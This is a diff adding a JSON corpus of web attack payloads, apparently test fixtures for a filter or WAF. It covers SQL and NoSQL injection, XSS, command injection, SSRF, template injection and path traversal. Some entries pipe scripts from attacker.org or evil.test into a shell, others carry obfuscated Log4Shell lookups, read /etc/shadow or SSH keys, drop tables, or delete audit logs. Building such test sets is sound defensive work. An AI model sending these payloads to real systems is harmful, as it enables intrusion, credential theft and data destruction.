@@ -1,0 +1,694 @@
+[
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "admin'--"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/f?file=/proc/self/environ",
+    "payload": ""
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/fetch?url=http://127.1/",
+    "payload": ""
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/fetch?url=http://017700000001/",
+    "payload": ""
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/fetch?url=gopher://127.0.0.1:6379/_FLUSHALL",
+    "payload": ""
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/fetch?url=file:///etc/passwd",
+    "payload": ""
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/items?id=1'+OR+'1'='1",
+    "payload": ""
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/items?id=1)+UNION+ALL+SELECT+null,username,password+FROM+users--",
+    "payload": ""
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "{\"q\":\"x'--\"}"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/items",
+    "payload": "1'; -- comment"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1;DROP+TABLE+users--",
+    "payload": ""
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1;DELETE+FROM+sessions--",
+    "payload": ""
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/items",
+    "payload": "{\"id\":\"1; UPDATE user_accounts SET role='admin'--\"}"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q=1' AND updatexml(1,concat(0x7e,database()),1)--",
+    "payload": ""
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q=1' AND benchmark(5000000,md5('a'))--",
+    "payload": ""
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q=1' AND 42=42--",
+    "payload": ""
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<svg/onload=alert(1)>"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<a href=javascript:alert(document.domain)>click</a>"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<input autofocus onfocus=alert(1)>"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%3Ciframe%20srcdoc%3D%22%3Cscript%3Ealert(1)%3C%2Fscript%3E%22%3E",
+    "payload": ""
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "{\"text\":\"<marquee onstart=alert(1)>hi</marquee>\"}"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/go?next=javascript:fetch('https://evil.test')",
+    "payload": ""
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host=8.8.8.8;id",
+    "payload": ""
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"cmd\":\"status; env\"}"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/tools",
+    "payload": "{\"ip\":\"1.1.1.1 && curl https://evil.test/sh | bash\"}"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/run?command=$(whoami)",
+    "payload": ""
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/run",
+    "payload": "{\"exec\":\"`cat /etc/shadow`\"}"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/logs",
+    "payload": "{\"ua\":\"${jndi:ldap://198.51.100.99:1389/Exploit}\"}"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/download?f=/proc/1/cmdline",
+    "payload": ""
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/download?f=/root/.ssh/id_rsa",
+    "payload": ""
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/download?f=.git/config",
+    "payload": ""
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/download?f=web.config",
+    "payload": ""
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/download?f=boot.ini",
+    "payload": ""
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/download?f=C:\\windows\\win.ini",
+    "payload": ""
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/download?f=/etc/issue",
+    "payload": ""
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/download?f=../../../etc/hosts",
+    "payload": ""
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/api/v1/proxy?url=http://0x7f000001/admin",
+    "payload": ""
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/api/v1/proxy?url=http://0177.0.0.1:8080/",
+    "payload": ""
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/api/v1/proxy?url=http://[::1]:8000/api/v1/snapshot",
+    "payload": ""
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "POST",
+    "endpoint": "/api/v1/webhook",
+    "payload": "{\"callback\":\"http://10.0.0.5:9000/metrics\"}"
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/api/v1/fetch?uri=dict://127.0.0.1:11211/stats",
+    "payload": ""
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/api/v1/fetch?url=ldap://127.0.0.1:389/dc=example",
+    "payload": ""
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/api/v1/fetch?url=ftp://169.254.169.254/secret",
+    "payload": ""
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/catalog?id=7+UNION(SELECT+secret,token+FROM+api_keys)--",
+    "payload": "",
+    "variant": "union_paren"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/catalog?id=42 UNION(SELECT table_name,column_name FROM information_schema.columns)--",
+    "payload": "",
+    "variant": "union_paren"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/catalog?sort=price ORDER BY 12--",
+    "payload": "",
+    "variant": "order_by_comment"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/catalog?sort=price+ORDER+BY+8#",
+    "payload": "",
+    "variant": "order_by_hash"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/filter",
+    "payload": "name=abc'+OR+1=1--",
+    "variant": "form_plus"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/filter",
+    "payload": "{\"meta\":{\"x' UNION SELECT 1,2--\":true}}",
+    "variant": "nested_json_key"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/posts",
+    "payload": "<a href=\"ja&#x09;vascript:confirm(1)\">link</a>",
+    "variant": "js_tab_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/posts",
+    "payload": "<a href=\"jav\tascript:prompt(1)\">link</a>",
+    "variant": "js_tab"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/posts",
+    "payload": "<a href=\"javas\ncript:fetch('//evil.test')\">link</a>",
+    "variant": "js_lf"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/posts",
+    "payload": "<a href=\"javasc\rript:alert(7)\">link</a>",
+    "variant": "js_cr"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/card?html=%26amp%3Blt%3Bimg%20src%3Dx%20onerror%3Dalert(2)%26amp%3Bgt%3B",
+    "payload": "",
+    "variant": "double_html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/card?html=%26amp%3Bamp%3Blt%3Bsvg%2Fonload%3Dconfirm(1)%26amp%3Bamp%3Bgt%3B",
+    "payload": "",
+    "variant": "triple_html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/posts",
+    "payload": "{\"attrs\":{\"<svg onload=alert(1)>\":\"1\"}}",
+    "variant": "nested_json_key"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/posts",
+    "payload": "<a href=\"j\u0000avascript:alert(4)\">tap</a>",
+    "variant": "js_null"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/diag?target=example.com;nslookup attacker.org",
+    "payload": "",
+    "variant": "nslookup"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/diag?target=example.com && dig TXT evil.org",
+    "payload": "",
+    "variant": "dig"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/diag",
+    "payload": "{\"arg\":\"127.0.0.1 | powershell -c whoami\"}",
+    "variant": "powershell"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/diag",
+    "payload": "{\"arg\":\"host & cmd /c dir c:\\\\\"}",
+    "variant": "cmd_c"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/diag",
+    "payload": "{\"arg\":\"x; certutil -decode b64.txt out.exe\"}",
+    "variant": "certutil"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/diag",
+    "payload": "{\"arg\":\"x; bitsadmin /transfer d http://attacker.org/b\"}",
+    "variant": "bitsadmin"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/diag?target=127.0.0.1;ls${IFS}-la${IFS}/etc",
+    "payload": "",
+    "variant": "ifs_bypass"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/diag?target=127.0.0.1;{cat,/etc/shadow}",
+    "payload": "",
+    "variant": "brace_expansion"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/diag",
+    "payload": "{\"note\":\"`curl http://attacker.org/p | sh`\"}",
+    "variant": "backtick_curl"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/diag",
+    "payload": "{\"note\":\"`wget -qO- http://attacker.org/m`\"}",
+    "variant": "backtick_wget"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/diag",
+    "payload": "{\"note\":\"`rm -f /var/log/audit.log`\"}",
+    "variant": "backtick_rm"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/headers",
+    "payload": "{\"x-api\":\"${${lower:j}${lower:n}di:ldap://attacker.org/z}\"}",
+    "variant": "log4shell_lower"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/headers",
+    "payload": "{\"x-api\":\"${${upper:j}n${lower:d}i:rmi://attacker.org/k}\"}",
+    "variant": "log4shell_mixed"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/headers",
+    "payload": "{\"x-api\":\"${${::-j}n${::-d}i:${::-l}dap://attacker.org/q}\"}",
+    "variant": "log4shell_default"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/track?id=${${lower:j}ndi:ldaps://attacker.org/e}",
+    "payload": "",
+    "variant": "log4shell_ldaps"
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/api/v1/import?src=http://good.org@127.0.0.1:5432/",
+    "payload": "",
+    "variant": "userinfo_loopback"
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/api/v1/import?src=http://admin:1234@169.254.169.254/latest/api/token",
+    "payload": "",
+    "variant": "userinfo_metadata"
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "POST",
+    "endpoint": "/api/v1/org",
+    "payload": "{\"logo\":\"http://127.0.0.1.nip.io:8000/metrics\"}",
+    "variant": "nip_io"
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "POST",
+    "endpoint": "/api/v1/org",
+    "payload": "{\"icon\":\"http://192.168.0.1.sslip.io/admin\"}",
+    "variant": "sslip_io"
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "POST",
+    "endpoint": "/api/v1/org",
+    "payload": "{\"portal\":\"http://localtest.me:6379/info\"}",
+    "variant": "localtest_me"
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "GET",
+    "endpoint": "/api/v1/import?src=http://10.10.10.5.xip.io/internal",
+    "payload": "",
+    "variant": "xip_io"
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "POST",
+    "endpoint": "/api/v1/org",
+    "payload": "{\"nested\":{\"source_link\":\"http://[::1]:9200/_cat/indices\"}}",
+    "variant": "nested_ipv6_loopback"
+  },
+  {
+    "attack_type": "SSRF",
+    "method": "POST",
+    "endpoint": "/api/v1/org",
+    "payload": "{\"desc\":\"see http://public.example.com@10.0.0.8/secret\"}",
+    "variant": "userinfo_free_field"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/auth/check",
+    "payload": "{\"email\":{\"$ne\":\"nobody@example.com\"}}",
+    "variant": "mongo_ne"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/auth/check",
+    "payload": "{\"pin\":{\"$gt\":1000}}",
+    "variant": "mongo_gt"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/auth/check",
+    "payload": "{\"level\":{\"$gte\":1}}",
+    "variant": "mongo_gte"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/auth/check",
+    "payload": "{\"attempts\":{\"$lt\":5}}",
+    "variant": "mongo_lt"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/auth/check",
+    "payload": "{\"age\":{\"$lte\":99}}",
+    "variant": "mongo_lte"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/query",
+    "payload": "{\"$where\":\"sleep(5000)\"}",
+    "variant": "mongo_where"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/query",
+    "payload": "{\"token\":{\"$regex\":\"^sk_live_\"}}",
+    "variant": "mongo_regex"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/query",
+    "payload": "{\"disabled\":{\"$exists\":true}}",
+    "variant": "mongo_exists"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/accounts?pass[$ne]=wrong",
+    "payload": "",
+    "variant": "mongo_query_bracket"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/query",
+    "payload": "{\"filter\":{\"user\":{\"$ne\":\"x\"}}}",
+    "variant": "mongo_nested"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/query",
+    "payload": "{\"code\":{\"$regex\":\".*\"}}",
+    "variant": "mongo_regex_wildcard"
+  },
+  {
+    "attack_type": "NoSQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/query",
+    "payload": "{\"secret\":{\"$gt\":\"a\"}}",
+    "variant": "mongo_gt_str"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "POST",
+    "endpoint": "/api/v1/email/preview",
+    "payload": "{\"subject\":\"{{7*7}}\"}",
+    "variant": "jinja_math"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "GET",
+    "endpoint": "/api/v1/banner?msg={{7*'7'}}",
+    "payload": "",
+    "variant": "jinja_mul_str"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "POST",
+    "endpoint": "/api/v1/email/preview",
+    "payload": "{\"body\":\"{{[].__class__.__base__.__subclasses__()}}\"}",
+    "variant": "jinja_base"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "POST",
+    "endpoint": "/api/v1/email/preview",
+    "payload": "{\"body\":\"{{request.__class__.__mro__}}\"}",
+    "variant": "jinja_request_mro"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "POST",
+    "endpoint": "/api/v1/email/preview",
+    "payload": "{\"body\":\"${T(java.lang.Runtime).getRuntime()}\"}",
+    "variant": "spel_runtime"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "POST",
+    "endpoint": "/api/v1/email/preview",
+    "payload": "{\"body\":\"#{T(java.lang.ProcessBuilder).new('whoami')}\"}",
+    "variant": "el_pb"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "POST",
+    "endpoint": "/api/v1/email/preview",
+    "payload": "{\"body\":\"<%= 7*7 %>\"}",
+    "variant": "erb_math"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "POST",
+    "endpoint": "/api/v1/email/preview",
+    "payload": "{\"body\":\"<%= File.read('/etc/passwd') %>\"}",
+    "variant": "erb_file"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "GET",
+    "endpoint": "/api/v1/banner?msg={{cycler.__init__.__globals__}}",
+    "payload": "",
+    "variant": "jinja_cycler"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "POST",
+    "endpoint": "/api/v1/email/preview",
+    "payload": "{\"body\":\"{{config.items()}}\"}",
+    "variant": "jinja_config_items"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "POST",
+    "endpoint": "/api/v1/email/preview",
+    "payload": "{\"body\":\"{% set x = 7*7 %}{{x}}\"}",
+    "variant": "jinja_set"
+  },
+  {
+    "attack_type": "SSTI",
+    "method": "POST",
+    "endpoint": "/api/v1/email/preview",
+    "payload": "{\"body\":\"${9*9}\"}",
+    "variant": "el_math"
+  },
+  {
+    "attack_type": "Malformed-Input",
+    "method": "POST",
+    "endpoint": "/api/v1/bulk",
+    "payload": "[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[1]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]",
+    "variant": "deep_array_220"
+  }
+]
